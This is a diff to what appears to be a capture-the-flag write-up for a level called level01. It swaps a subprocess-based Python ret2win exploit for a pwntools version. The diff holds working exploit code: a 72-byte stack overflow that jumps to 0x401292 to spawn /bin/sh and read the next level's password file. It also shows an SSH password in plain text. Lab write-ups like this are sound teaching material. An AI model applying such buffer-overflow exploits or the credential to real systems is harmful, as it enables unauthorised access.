@@ -72,47 +72,24 @@ payload = b"A"*72 + p64(0x401292)
 
 > ⚠️ **Why a plain pipe (`payload | ono`) fails**: `run_diagnostic` calls `read(0, op_id, 256)` **once**, swallowing both the payload and any shell commands → the spawned `/bin/sh` only gets EOF and dies. You must **send the payload first so `read` consumes it, then feed commands once the shell is up.**
 
+Delivery is **pwntools + SSH, single-shot**. Because `read(0, op_id, 256)` fires once,
+we `send` the payload, pause for `/bin/sh` to come up, then `sendline` the command.
+
 ```python
-#!/usr/bin/env python3
-# ret2win: overflow op_id[64] (offset 72) -> 0x401292 (past cmp/jne in maintenance_exec)
-import os, re, subprocess, threading, time
-from struct import pack
+import time
+from pwn import *
+context.clear(arch='amd64', os='linux')
 
-TARGET, FLAG = "/home/level01/ono", "/home/flag01/.pass"
-def p64(v): return pack("<Q", v)
-payload = b"A"*72 + p64(0x401292)
+MAINTENANCE, PAD = 0x401292, 72      # No PIE -> fixed address, offset 72
 
-out = bytearray(); lock = threading.Lock()
-def rdr(s):
-    for ch in iter(lambda: s.read(1), b""):
-        with lock: out.extend(ch)
-def wait_idle(to=3.0, quiet=0.25):              # output stalled => blocked on read()
-    last, changed, end = -1, time.time(), time.time()+to
-    while time.time() < end:
-        with lock: cur = len(out)
-        if cur != last: last, changed = cur, time.time()
-        elif time.time()-changed >= quiet: return
-        time.sleep(0.02)
+shell = ssh(host='localhost', user='level01', port=4242,
+            password='czugaihitjx0lys47blkh0qwtzz1c9g6')
+io = shell.process(['/home/level01/ono'], env={})
 
-p = subprocess.Popen([TARGET], stdin=subprocess.PIPE, stdout=subprocess.PIPE,
-                     stderr=subprocess.STDOUT, bufsize=0)
-threading.Thread(target=rdr, args=(p.stdout,), daemon=True).start()
-
-wait_idle(); p.stdin.write(payload); p.stdin.flush()   # read() consumes payload -> /bin/sh
-time.sleep(0.4)
-drive = b"echo ===SHELL===; id; cat %s; echo ===DONE===\n" % FLAG.encode()
-for _ in range(15):
-    if p.poll() is not None: break
-    try: p.stdin.write(drive); p.stdin.flush()
-    except BrokenPipeError: break
-    with lock:
-        if b"===DONE===" in bytes(out): break
-    time.sleep(0.4)
-with lock: res = bytes(out)
-try: p.kill()
-except Exception: pass
-m = re.search(rb"[a-z0-9]{32}", res)
-print("\n[+] flag01 = %s" % (m.group(0).decode() if m else "FAIL"))
+io.send(b'A'*PAD + p64(MAINTENANCE))     # overwrite return address -> maintenance_exec
+time.sleep(0.3)                          # let read() return and /bin/sh spawn first
+io.sendline(b'cat /home/flag01/.pass; exit')
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 **Result:**
